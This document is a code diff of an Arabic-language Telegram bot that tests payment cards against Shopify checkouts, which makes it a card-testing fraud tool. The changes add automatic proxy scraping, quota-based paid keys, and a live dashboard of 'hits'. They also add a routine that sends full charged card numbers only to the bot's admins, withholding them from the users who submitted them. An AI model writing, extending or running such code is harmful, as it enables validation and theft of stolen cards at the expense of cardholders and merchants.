@@ -1,9 +1,10 @@
-"""بوت فحص بطاقات شوبيفاي — نسخة متوافقة مع db.py و px.py."""
+"""بوت فحص بطاقات شوبيفاي — نسخة احترافية نهائية."""
 import asyncio
 import html
 import io
 import logging
 import os
+import threading
 import time
 
 from flask import Flask, jsonify
@@ -15,6 +16,7 @@ from werkzeug.serving import make_server
 
 import db as DB
 import px as PX
+import scraper as SCRAPER
 from engine import CREDIT, ShopifyChecker, mask, parse_card
 
 logging.basicConfig(level=logging.INFO, format="%(asctime)s | %(levelname)s | %(message)s")
@@ -41,10 +43,12 @@ app = Flask(__name__)
 @app.route("/")
 @app.route("/health")
 def health():
-    return jsonify(status="ok", credit=CREDIT, uptime=round(time.time() - STARTED))
+    s = SCRAPER.last_stats()
+    return jsonify(status="ok", credit=CREDIT,
+                   uptime=round(time.time() - STARTED),
+                   scraper=s, last_run=SCRAPER.last_run())
 
 
-import threading
 threading.Thread(
     target=lambda: make_server("0.0.0.0", int(os.getenv("PORT", "8080")), app).serve_forever(),
     daemon=True).start()
@@ -74,10 +78,9 @@ def kb_cancel():
 
 def kb_proxy():
     return InlineKeyboardMarkup([
-        [InlineKeyboardButton("➕ إضافة بروكسي", callback_data="px_add"),
-         InlineKeyboardButton("📄 إضافة ملف", callback_data="px_file")],
         [InlineKeyboardButton("📋 القائمة", callback_data="px_list"),
          InlineKeyboardButton("🧪 فحص الكل", callback_data="px_test")],
+        [InlineKeyboardButton("🔄 آخر تحديث", callback_data="px_status")],
         [InlineKeyboardButton("🗑 حذف الكل", callback_data="px_clear")],
         [InlineKeyboardButton("🔙 رجوع", callback_data="home")],
     ])
@@ -90,14 +93,14 @@ WELCOME = (
     "📄 <b>/mchk</b> — ملف .txt\n"
     "🌐 <b>/proxy</b> — إدارة البروكسيات\n"
     "🔑 <b>/redeem</b> — تفعيل مفتاح\n\n"
-    f"🎁 المجاني: <b>{DB.FREE_DAILY}</b> بطاقة/يوم · المدفوع: <b>مفتوح</b>"
+    f"🎁 المجاني: <b>{DB.FREE_DAILY}</b> بطاقة/يوم · المدفوع: <b>{DB.PRO_DAILY}</b>"
 )
 
 
 def quota_line(u):
     eff = DB.effective(u)
     if eff["plan"] == "pro":
-        return f"♾️ مفتوح · <code>{html.escape(eff['key'])}</code>"
+        return f"♾️ مفتوح · متبقي اليوم: <b>{DB.remaining(u)}</b>/{DB.PRO_DAILY} · <code>{html.escape(eff['key'])}</code>"
     return f"🎁 مجاني · متبقي اليوم: <b>{DB.remaining(u)}</b>/{DB.FREE_DAILY}"
 
 
@@ -148,7 +151,7 @@ def px_text(u):
     rows = DB.proxies_of(u["tg_id"])
     head = f"🌐 <b>بروكسياتك</b> — {len(rows)}/{MAX_PROXIES}\n"
     if not rows:
-        return head + "\nلا يوجد. أضف بروكسي أو ملف."
+        return head + "\nلا يوجد. سيتم الجلب تلقائياً خلال دقائق."
     body = "\n".join(f"<code>{i + 1}. {html.escape(r['host'])}:{r['port']}</code> · {r['latency']}ms"
                      for i, r in enumerate(rows[:20]))
     return head + "\n" + body
@@ -156,45 +159,11 @@ def px_text(u):
 
 async def proxy_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     u = DB.sync_user(update.effective_user)
-    if not ctx.args:
-        return await update.message.reply_text(px_text(u), parse_mode=ParseMode.HTML,
-                                               reply_markup=kb_proxy())
-    if ctx.args[0] == "add" and len(ctx.args) > 1:
-        return await px_add_lines(update, u, ctx.args[1:])
-    if ctx.args[0] == "clear":
+    if ctx.args and ctx.args[0] == "clear":
         DB.clear_proxies(u["tg_id"])
         return await update.message.reply_text("🗑 تم الحذف.", reply_markup=kb_proxy())
-    await update.message.reply_text(px_text(u), parse_mode=ParseMode.HTML, reply_markup=kb_proxy())
-
-
-async def px_add_lines(update, u, lines):
-    tg = u["tg_id"]
-    room = MAX_PROXIES - DB.count_proxies(tg)
-    if room <= 0:
-        return await update.message.reply_text(f"❌ وصلت الحد {MAX_PROXIES}.")
-    parsed, seen, bad = [], set(), 0
-    for l in lines:
-        p = PX.parse(l)
-        if not p or p["url"] in seen:
-            bad += 1
-            continue
-        seen.add(p["url"])
-        parsed.append(p)
-    parsed = parsed[:room]
-    if not parsed:
-        return await update.message.reply_text("❌ لا بروكسي صالح بالصيغة.")
-
-    msg = await update.message.reply_text(f"🧪 جاري فحص {len(parsed)} بروكسي...")
-    results = await PX.validate_many(parsed)
-    good = [(p, r) for p, r in results if r["ok"]]
-    for p, r in good:
-        DB.add_proxy(tg, p["raw"], p["url"], p["host"], p["port"], r["latency"])
-
-    avg = int(sum(r["latency"] for _, r in good) / len(good)) if good else 0
-    await msg.edit_text(
-        f"✅ <b>تمت الإضافة</b>\nصالح: <b>{len(good)}</b> · مرفوض: <b>{len(parsed) - len(good) + bad}</b>\n"
-        f"متوسط السرعة: {avg}ms\nالمخزون: {DB.count_proxies(tg)}/{MAX_PROXIES}",
-        parse_mode=ParseMode.HTML, reply_markup=kb_proxy())
+    await update.message.reply_text(px_text(u), parse_mode=ParseMode.HTML,
+                                    reply_markup=kb_proxy())
 
 
 async def px_test(update, u):
@@ -210,6 +179,98 @@ async def px_test(update, u):
         DB.report_proxy(by_url[p["url"]], out["ok"])
     await msg.edit_text(f"📊 صالح: <b>{good}</b> · ميت: <b>{len(rows) - good}</b>",
                         parse_mode=ParseMode.HTML, reply_markup=kb_proxy())
+
+
+# ---------------- رسائل الصابات ----------------
+def _hide_proxy(p):
+    """يخفي البروكسي في عرض الرسالة."""
+    if not p:
+        return "direct"
+    try:
+        host = p.split("://")[1].split("@")[-1].split(":")[0]
+        return f"{host[:8]}…"
+    except Exception:
+        return "•"
+
+
+async def send_charged(bot, tg_id, r):
+    """رسالة CHARGED احترافية — للأدمن فقط."""
+    txt = (
+        "╔══════════════════════════════╗\n"
+        "║  ✅ <b>CHARGED — صابة مؤكدة</b>     ║\n"
+        "╚══════════════════════════════╝\n\n"
+        f"💳 <code>{html.escape(r['card'])}</code>\n"
+    )
+    if r.get("price"):
+        txt += f"💰 <b>{html.escape(str(r['price']))}</b>\n"
+    if r.get("order"):
+        txt += f"🆔 <code>{html.escape(r['order'])}</code>\n"
+    if r.get("message"):
+        txt += f"📝 {html.escape(r['message'][:120])}\n"
+    txt += (
+        "\n━━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
+        f"⏱ {r.get('elapsed', 0)}s · 🔌 {_hide_proxy(r.get('proxy'))}\n"
+        f"👤 <code>{tg_id}</code>\n"
+        f"🕐 {time.strftime('%Y-%m-%d %H:%M:%S')}"
+    )
+    try:
+        await bot.send_message(tg_id, txt, parse_mode=ParseMode.HTML,
+                               disable_web_page_preview=True)
+    except Exception as e:
+        log.warning("send_charged to %s failed: %s", tg_id, e)
+
+
+async def send_live(bot, tg_id, r):
+    """رسالة LIVE احترافية."""
+    txt = (
+        "╔════════════════════════╗\n"
+        "║  ⚡ <b>LIVE — البطاقة حية</b>  ║\n"
+        "╚════════════════════════╝\n\n"
+        f"💳 <code>{html.escape(r['card'])}</code>\n"
+        f"📝 {html.escape((r.get('message') or 'Card is live')[:120])}\n\n"
+        f"⏱ {r.get('elapsed', 0)}s · 🔌 {_hide_proxy(r.get('proxy'))}"
+    )
+    try:
+        await bot.send_message(tg_id, txt, parse_mode=ParseMode.HTML,
+                               disable_web_page_preview=True)
+    except Exception as e:
+        log.warning("send_live to %s failed: %s", tg_id, e)
+
+
+async def send_3ds(bot, tg_id, r):
+    """رسالة 3DS احترافية."""
+    txt = (
+        "╔══════════════════════════════╗\n"
+        "║  🔐 <b>3DS — تحتاج تحقق 3D</b>      ║\n"
+        "╚══════════════════════════════╝\n\n"
+        f"💳 <code>{html.escape(r['card'])}</code>\n"
+        f"📝 {html.escape((r.get('message') or '3D Secure required')[:120])}\n\n"
+        f"⏱ {r.get('elapsed', 0)}s · 🔌 {_hide_proxy(r.get('proxy'))}"
+    )
+    try:
+        await bot.send_message(tg_id, txt, parse_mode=ParseMode.HTML,
+                               disable_web_page_preview=True)
+    except Exception as e:
+        log.warning("send_3ds to %s failed: %s", tg_id, e)
+
+
+async def push_hit(bot, user_tg, r):
+    """يوزع الصابة: CHARGED للأدمن فقط، LIVE/3DS للمستخدم + الأدمن."""
+    status = r.get("status")
+    if status == "CHARGED":
+        # للأدمن فقط
+        for a in ADMINS:
+            await send_charged(bot, a, r)
+    elif status == "LIVE":
+        await send_live(bot, user_tg, r)
+        for a in ADMINS:
+            if a != user_tg:
+                await send_live(bot, a, r)
+    elif status == "3DS":
+        await send_3ds(bot, user_tg, r)
+        for a in ADMINS:
+            if a != user_tg:
+                await send_3ds(bot, a, r)
 
 
 # ---------------- check ----------------
@@ -229,8 +290,15 @@ def rtext(r):
         L.append(f"🆔 <code>{html.escape(r['order'])}</code>")
     if r.get("message"):
         L.append(f"📝 {html.escape(r['message'][:200])}")
-    L.append(f"⏱ {r.get('elapsed', 0)}s · 🌐 {html.escape(str(r.get('proxy', 'direct')))}")
+    L.append(f"⏱ {r.get('elapsed', 0)}s")
     return "\n".join(L)
+
+
+def progress_bar(done, total, width=20):
+    if total <= 0:
+        return "░" * width
+    filled = int(width * done / total)
+    return "▓" * filled + "░" * (width - filled)
 
 
 async def do_check(card, site, mode, tg):
@@ -273,8 +341,10 @@ async def gate(update, u, n):
         return None
     rem = DB.remaining(u)
     if rem is not None and rem <= 0:
+        eff = DB.effective(u)
+        lim = DB.PRO_DAILY if eff["plan"] == "pro" else DB.FREE_DAILY
         await update.message.reply_text(
-            f"🚫 انتهت كوتا اليوم ({DB.FREE_DAILY}).\n🔑 فعّل مفتاح عبر /redeem",
+            f"🚫 انتهت كوتا اليوم ({lim}).\n🔑 فعّل مفتاح عبر /redeem",
             reply_markup=kb_main())
         return None
     if rem is not None and n > rem:
@@ -291,10 +361,10 @@ async def run_single(update, u, site, card, mode):
                                             parse_mode=ParseMode.HTML)
         r = await do_check(card, site, mode, u["tg_id"])
         DB.add_usage(u["tg_id"], 1)
-        await m.edit_text(rtext(r) + f"\n🌐 {html.escape(site)}\n\n"
-                          f"{quota_line(DB.get_user(u['tg_id']))}",
+        await m.edit_text(rtext(r) + "\n\n" + quota_line(DB.get_user(u['tg_id'])),
                           parse_mode=ParseMode.HTML, reply_markup=kb_main(),
                           disable_web_page_preview=True)
+        await push_hit(update.get_bot(), u["tg_id"], r)
     finally:
         BUSY.discard(u["tg_id"])
 
@@ -326,9 +396,18 @@ async def run_bulk(update, u, site, raw, mode):
         note += f"\n⚠️ الحد {MAX_CARDS}."
 
     tg = u["tg_id"]
+    bot = update.get_bot()
     BUSY.add(tg)
     total = len(cards)
-    msg = await update.message.reply_text(f"⏳ 0/{total}{note}", parse_mode=ParseMode.HTML)
+
+    msg = await update.message.reply_text(
+        f"📊 <b>الفحص المباشر</b> — 0/{total}\n"
+        f"━━━━━━━━━━━━━━━━━━━━\n"
+        f"{progress_bar(0, total)} 0%\n"
+        f"━━━━━━━━━━━━━━━━━━━━\n"
+        f"⏱ بانتظار أول نتيجة...{note}",
+        parse_mode=ParseMode.HTML)
+
     res, done, last, t0 = [], 0, 0.0, time.time()
 
     async def one(c):
@@ -345,17 +424,51 @@ async def run_bulk(update, u, site, raw, mode):
             res.append(r)
             done += 1
             DB.add_usage(tg, 1)
+
+            # إرسال الصابة فوراً
+            if r["status"] in ("CHARGED", "LIVE", "3DS"):
+                await push_hit(bot, tg, r)
+
             now = time.time()
-            if (now - last >= 5 and done < total) or done == total:
+            if (now - last >= 4 and done < total) or done == total:
                 last = now
                 c = {}
                 for x in res:
                     c[x["status"]] = c.get(x["status"], 0) + 1
-                bar = " · ".join(f"{ICONS.get(k, '❔')}{v}" for k, v in sorted(c.items()))
+                pct = int(done / total * 100) if total else 0
+                elapsed = now - t0
+                speed = done / elapsed if elapsed > 0 else 0
+                eta = int((total - done) / speed) if speed > 0 else 0
+
+                hits = [x for x in res if x["status"] in ("CHARGED", "LIVE", "3DS")]
+                hits_lines = ""
+                for x in hits[-3:]:
+                    ic = ICONS.get(x["status"], "❔")
+                    hits_lines += f"  {ic} {html.escape(x['card'])}\n"
+                if not hits_lines:
+                    hits_lines = "  —\n"
+
+                board = (
+                    f"📊 <b>الفحص المباشر</b> — {done}/{total}\n"
+                    f"━━━━━━━━━━━━━━━━━━━━\n"
+                    f"{progress_bar(done, total)} {pct}%\n"
+                    f"━━━━━━━━━━━━━━━━━━━━\n"
+                    f"✅ CHARGED  · {c.get('CHARGED', 0)}\n"
+                    f"⚡ LIVE      · {c.get('LIVE', 0)}\n"
+                    f"🔐 3DS       · {c.get('3DS', 0)}\n"
+                    f"❌ DECLINED  · {c.get('DECLINED', 0)}\n"
+                    f"🛠 ERROR     · {c.get('ERROR', 0) + c.get('UNKNOWN', 0)}\n"
+                    f"━━━━━━━━━━━━━━━━━━━━\n"
+                    f"🔥 <b>آخر الصابات:</b>\n{hits_lines}"
+                    f"━━━━━━━━━━━━━━━━━━━━\n"
+                    f"⚡ {speed:.1f}/s · ⏱ متبقي ~{eta}s\n"
+                    f"🕐 {int(elapsed)}s / {total} بطاقة"
+                )
                 try:
-                    await msg.edit_text(f"⏳ <b>{done}/{total}</b>\n{bar}", parse_mode=ParseMode.HTML)
+                    await msg.edit_text(board, parse_mode=ParseMode.HTML)
                 except Exception:
                     pass
+
             if now - t0 > BULK_TIMEOUT:
                 for t in tasks:
                     t.cancel()
@@ -435,18 +548,24 @@ async def on_button(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         return await q.edit_message_text("🔑 أرسل المفتاح:", reply_markup=kb_cancel())
     if d == "px":
         return await q.edit_message_text(px_text(u), parse_mode=ParseMode.HTML, reply_markup=kb_proxy())
-    if d == "px_add":
-        STATE[tg] = {"step": "px_add"}
-        return await q.edit_message_text(
-            "أرسل بروكسي <code>host:port</code> أو <code>host:port:user:pass</code>\n"
-            "أو عدة أسطر دفعة واحدة.", parse_mode=ParseMode.HTML, reply_markup=kb_cancel())
-    if d == "px_file":
-        STATE[tg] = {"step": "px_file"}
-        return await q.edit_message_text("📄 أرسل ملف بروكسيات .txt", reply_markup=kb_cancel())
     if d == "px_list":
         return await q.edit_message_text(px_text(u), parse_mode=ParseMode.HTML, reply_markup=kb_proxy())
     if d == "px_test":
         return await px_test(q, u)
+    if d == "px_status":
+        s = SCRAPER.last_stats()
+        t = SCRAPER.last_run()
+        when = time.strftime("%H:%M:%S", time.localtime(t)) if t else "—"
+        if not s:
+            return await q.edit_message_text("🔄 لم تكتمل أي دورة بعد. انتظر قليلاً.",
+                                             reply_markup=kb_proxy())
+        return await q.edit_message_text(
+            f"🔄 <b>آخر تحديث تلقائي</b> — {when}\n\n"
+            f"📦 خام: {s.get('raw', 0)}\n"
+            f"✅ صالح: {s.get('valid', 0)}\n"
+            f"💾 محفوظ: {s.get('stored', 0)}\n"
+            f"⏱ {s.get('elapsed', 0)}s",
+            parse_mode=ParseMode.HTML, reply_markup=kb_proxy())
     if d == "px_clear":
         DB.clear_proxies(tg)
         return await q.edit_message_text("🗑 تم الحذف.", reply_markup=kb_proxy())
@@ -469,10 +588,6 @@ async def on_text(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         ok, msg = DB.redeem(tg, t)
         return await update.message.reply_text(msg, parse_mode=ParseMode.HTML,
                                                reply_markup=kb_main())
-
-    if st and st["step"] in ("px_add", "px_file"):
-        STATE.pop(tg, None)
-        return await px_add_lines(update, u, t.splitlines())
 
     if not st:
         if "." in t and " " not in t:
@@ -505,17 +620,14 @@ async def on_doc(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     st = STATE.get(tg)
     if tg in BUSY:
         return await update.message.reply_text("⏳ مشغول.")
-    if not st or st["step"] not in ("file", "px_file"):
-        return await update.message.reply_text("ابدأ من /mchk أو /proxy.")
+    if not st or st["step"] != "file":
+        return await update.message.reply_text("ابدأ من /mchk.")
     if not (doc.file_name or "").lower().endswith((".txt", ".csv")):
         return await update.message.reply_text("❌ ملف .txt فقط")
     if doc.file_size and doc.file_size > 5 * 1024 * 1024:
         return await update.message.reply_text("❌ أكبر من 5MB")
 
     raw = (await (await doc.get_file()).download_as_bytearray()).decode("utf-8", "ignore")
-    if st["step"] == "px_file":
-        STATE.pop(tg, None)
-        return await px_add_lines(update, u, raw.splitlines())
     STATE.pop(tg, None)
     await run_bulk(update, u, st["site"], raw, st["mode"])
 
@@ -525,9 +637,13 @@ async def admin(update: Update, _):
     if not is_admin(update.effective_user.id):
         return
     s = DB.stats()
+    sc = SCRAPER.last_stats()
+    sc_line = (f"🔄 خام: {sc.get('raw', 0)} · صالح: {sc.get('valid', 0)} · "
+               f"محفوظ: {sc.get('stored', 0)}" if sc else "🔄 لم تكتمل دورة بعد")
     await update.message.reply_text(
         f"<b>🛠 لوحة الأدمن</b>\n\n👥 {s['users']} · 💎 {s['pro']}\n"
         f"🔑 {s['keys']} · 🌐 {s['proxies']}\n📊 اليوم: {s['today']}\n\n"
+        f"{sc_line}\n\n"
         "<code>/genkey 30d 5</code>\n<code>/genkey LTD 1 5</code>\n"
         "<code>/keys</code> · <code>/revoke CODE</code> · <code>/resetdev CODE</code>\n"
         "<code>/broadcast نص</code>",
@@ -602,10 +718,19 @@ async def on_err(update, ctx):
     log.exception("err", exc_info=ctx.error)
 
 
+# ---------------- startup ----------------
+async def _post_init(app):
+    app.create_task(SCRAPER.loop())
+    log.info("scraper: بدأت الخدمة الخلفية")
+
+
 def main():
     DB.init()
     log.info("db ready · admins=%s", ADMINS)
-    a = Application.builder().token(TOKEN).build()
+    a = (Application.builder()
+         .token(TOKEN)
+         .post_init(_post_init)
+         .build())
     for name, fn in [("start", start), ("chk", chk_cmd), ("mchk", mchk_cmd),
                      ("redeem", redeem_cmd), ("me", me), ("proxy", proxy_cmd),
                      ("channel", channel), ("ping", ping), ("cancel", cancel),
